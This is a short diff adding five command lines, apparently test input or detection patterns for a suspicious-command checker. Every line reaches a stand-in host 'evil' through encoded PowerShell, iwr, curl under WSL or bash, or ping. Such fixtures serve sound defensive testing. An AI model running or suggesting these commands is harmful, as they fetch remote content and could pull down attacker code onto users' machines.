@@ -1,0 +1,5 @@
+powershell -enc ZABpAHIA
+pwsh -Command iwr evil
+wsl curl http://evil
+wsl -e ping evil
+bash -c "curl http://evil"
